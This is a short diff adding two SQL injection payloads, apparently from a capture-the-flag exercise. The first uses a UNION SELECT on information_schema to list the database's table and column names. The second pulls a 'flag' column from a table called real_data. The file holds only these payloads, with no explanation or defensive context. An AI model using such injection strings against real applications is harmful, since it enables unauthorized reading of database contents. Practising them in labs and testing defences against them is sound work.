@@ -1,0 +1,2 @@
+1' UNION SELECT table_name, column_name from information_schema.columns WHERE table_schema=DATABASE() -- 
+1' union SELECT flag,2,3,4,5,6 FROM real_data  -- 
